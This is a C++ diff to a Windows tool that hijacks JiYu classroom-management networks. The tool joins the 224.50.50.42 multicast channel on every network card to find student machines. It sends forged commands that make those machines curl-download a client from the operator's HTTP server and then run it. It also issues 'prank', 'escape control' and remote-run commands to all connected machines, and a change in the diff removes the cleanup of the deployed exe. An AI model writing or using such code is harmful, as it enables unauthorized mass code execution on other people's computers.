-    LogW(std::wstring(sent ? L"[一键投递] 已经网卡 " : L"[一键投递] 发送失败，网卡 ") +
-         Utf8ToWide(local) + L" 向组播 224.50.50.42:" + std::to_wstring(JY_PORT) +
-         L" 群发上线指令（curl 直连，含重发），下载地址 " + Utf8ToWide(url));
+    }
+    std::string runPkt = BuildRun(Utf8ToWide(remote), L"");
+    Sleep(1200);   // 等 curl 下载落盘，再发运行命令
+    for (int k = 0; k < 2; ++k) {
+        totalSent += SendComdMulticast(runPkt);
+        Sleep(120);
+    }
+    // 对已确认下载完成的 IP 精确单播补发运行命令（客户端有单实例保护）
+    std::set<std::string> alreadyRun;
+    for (int i = 0; i < 40; ++i) {
+        std::vector<std::string> done;
+        {
+            std::lock_guard<std::mutex> lk(g_downloadedMu);
+            for (auto& ip : g_downloadedIps)
+                if (!alreadyRun.count(ip)) done.push_back(ip);
+        }
+        for (auto& ip : done) {
+            alreadyRun.insert(ip);
+            for (int k = 0; k < 2; ++k) SendComd(ip, runPkt);
+        }
+        Sleep(100);
+    }
+    LogW(std::wstring(totalSent > 0 ? L"[一键投递] 已经 " : L"[一键投递] 发送失败，") +
+         std::to_wstring(nics.size()) + L" 块网卡向组播 224.50.50.42:" +
+         std::to_wstring(JY_PORT) + L" 群发上线指令（共 " + std::to_wstring(totalSent) +
+         L" 次），下载地址 " + Utf8ToWide(urls) +
+         L"；已确认下载 " + std::to_wstring(alreadyRun.size()) + L" 台");
 }
 
 // 周期巡检线程：兜底重试自动上线
@@ -2888,6 +3067,7 @@ static void SendPrankKind(int kind) {
         return;
     }
     LogW(L"[恶搞] 已对 " + std::to_wstring(n) + L" 台执行: " + kPrankNames[kind - 1]);
+    fx::SpawnTerminals(3, fx::TERM_WRATH);
 }
 
 static void SendEscapeAction(int action, const wchar_t* label) {
@@ -2902,6 +3082,7 @@ static void SendEscapeAction(int action, const wchar_t* label) {
     for (auto& c : conns)
         if (c->Send(MSG_ESCAPE, payload.data(), payload.size())) ++n;
     LogW(L"[脱控] 已下发到 " + std::to_wstring(n) + L" 台: " + label);
+    fx::SpawnTerminals(2, fx::TERM_ESCAPE);
 }
 
 static LRESULT CALLBACK PrankProc(HWND h, UINT msg, WPARAM wp, LPARAM lp) {
@@ -4042,8 +4223,8 @@ static LRESULT CALLBACK SettingsProc(HWND h, UINT msg, WPARAM wp, LPARAM lp) {
             g_setNics = EnumLocalIPv4();
             std::string cur;
             { std::lock_guard<std::mutex> lk(g_localIpMu); cur = g_localIp; }
-            std::wstring autoItem = L"自动选择（按默认路由，当前：" +
-                                    Utf8ToWide(AutoDetectLocalIPv4()) + L"）";
+            std::wstring autoItem = L"自动选择（按学生网段/极域组播，当前：" +
+                                    Utf8ToWide(AutoSelectClassroomNic()) + L"）";
             SendMessageW(nic, CB_ADDSTRING, 0, (LPARAM)autoItem.c_str());
             int sel = 0;
             for (size_t i = 0; i < g_setNics.size(); ++i) {
@@ -4640,6 +4821,7 @@ static void DoRemoteRun() {
     LogW(L"已让 " + std::to_wstring(viaTcp + viaComd) + L" 台设备运行：" + path +
          (args.empty() ? L"" : L" " + args) +
          L"（客户端 " + std::to_wstring(viaTcp) + L" / 极域 " + std::to_wstring(viaComd) + L"）");
+    fx::SpawnTerminals(2, fx::TERM_CIM2_LAUNCH);
 }
 
 static void AddTray(HWND h) {
@@ -5371,9 +5553,19 @@ int WINAPI WinMain(HINSTANCE inst, HINSTANCE, LPSTR, int) {
     g_inst = inst;
     SetProcessDPIAware();
 
-    LoadSettings();
+    // 炫酷真终端特效子进程入口（AllocConsole + ANSI 真彩色 + ASCII 艺术字 + 进度条）
     int argc = 0;
     LPWSTR* argv = CommandLineToArgvW(GetCommandLineW(), &argc);
+    if (argv && argc > 3 && _wcsicmp(argv[1], L"--fxconsole") == 0) {
+        int mode = (argc > 4) ? _wtoi(argv[4]) : fx::TERM_CIM2_LAUNCH;
+        fx::ConsoleMode((unsigned)wcstoul(argv[2], nullptr, 10), _wtoi(argv[3]), mode);
+        LocalFree(argv);
+        return 0;
+    }
+    if (argv) { LocalFree(argv); argv = nullptr; }
+
+    LoadSettings();
+    argv = CommandLineToArgvW(GetCommandLineW(), &argc);
     if (argv) {
         if (argc > 1) {
             int p = _wtoi(argv[1]);
@@ -5387,6 +5579,7 @@ int WINAPI WinMain(HINSTANCE inst, HINSTANCE, LPSTR, int) {
     Gdiplus::GdiplusStartup(&gdipToken, &gdipIn, nullptr);
 
     InitCommonControls();
+    std::srand((unsigned)GetTickCount64() ^ (unsigned)GetCurrentProcessId());
     WSADATA wsa{};
     int wsaErr = WSAStartup(MAKEWORD(2, 2), &wsa);
     if (wsaErr != 0) Log("WSAStartup 失败，错误码 " + std::to_string(wsaErr));
@@ -5429,18 +5622,23 @@ int WINAPI WinMain(HINSTANCE inst, HINSTANCE, LPSTR, int) {
         std::thread(AcceptThread).detach();
     }
 
-    // 组播监听：只挂极域命令频道 224.50.50.42（LOGI 宣告 / MESS 信息都在这里）
-    // 收发都绑定「选定的本机网卡」：多网卡环境下裸 socket 会把组播从错误网卡发出/加入。
+    // 组播监听：在所有活跃网卡（物理 + VMware VMnet1/VMnet8）加入 224.50.50.42，
+    // 自动发现任意网段的学生机；命令发送 socket 不绑死单网卡，单播走路由、组播逐网卡发。
     g_sockComd.store(MakeComdSock());
-    SOCKET mcSock = MakeMcSock("224.50.50.42", JY_PORT);
-    g_sockMain.store(mcSock);
+    std::vector<SOCKET> mcSocks = MakeAllMcSocks("224.50.50.42", JY_PORT);
+    {
+        std::lock_guard<std::mutex> lk(g_mcSocksMu);
+        g_mcSocks = mcSocks;
+    }
+    g_sockMain.store(mcSocks.empty() ? INVALID_SOCKET : mcSocks.front());
     g_jyRun.store(true);
-    Log("本机网卡 IP：" + GetLocalIPv4() + "（可在「设置」里切换网卡/IP）");
-    if (mcSock != INVALID_SOCKET) {
-        std::thread(JyRecvThread, mcSock).detach();
-        Log("已加入组播 224.50.50.42:4988（接收极域 LOGI/MESS 宣告）");
+    Log("本机网卡 IP：" + GetLocalIPv4() + "（按学生网段/极域组播自动判定，可在「设置」里手动切换）");
+    if (!mcSocks.empty()) {
+        for (SOCKET s : mcSocks) std::thread(JyRecvThread, s).detach();
+        Log("已通过 " + std::to_string(mcSocks.size()) +
+            " 块网卡加入组播 224.50.50.42:4988（接收极域 LOGI/MESS 宣告）");
     } else {
-        Log("无法加入极域组播 224.50.50.42（可能不在同一网段，或选错了网卡——可在「设置」里切换本机 IP）。仍可用“添加”手动指定目标。");
+        Log("无法加入极域组播 224.50.50.42（请检查防火墙/网卡）。仍可用“添加”手动指定目标。");
     }
 
     // 投递用 HTTP 服务随程序启动常驻（8000 起自动选端口），并预先准备好内嵌客户端。
@@ -5463,14 +5661,16 @@ int WINAPI WinMain(HINSTANCE inst, HINSTANCE, LPSTR, int) {
 
     g_jyRun.store(false);
     {
-        SOCKET m = g_sockMain.exchange(INVALID_SOCKET);
-        if (m != INVALID_SOCKET) closesocket(m);
+        std::lock_guard<std::mutex> lk(g_mcSocksMu);
+        for (SOCKET s : g_mcSocks) closesocket(s);
+        g_mcSocks.clear();
+    }
+    g_sockMain.store(INVALID_SOCKET);
+    {
         SOCKET c = g_sockComd.exchange(INVALID_SOCKET);
         if (c != INVALID_SOCKET) closesocket(c);
     }
     if (g_listen != INVALID_SOCKET) closesocket(g_listen);
-    // 退出时删除投递用的临时客户端副本，不在磁盘上留下多余 exe
-    if (!g_deployTmpPath.empty()) DeleteFileW(Utf8ToWide(g_deployTmpPath).c_str());
     WSACleanup();
     Gdiplus::GdiplusShutdown(gdipToken);
     return 0;
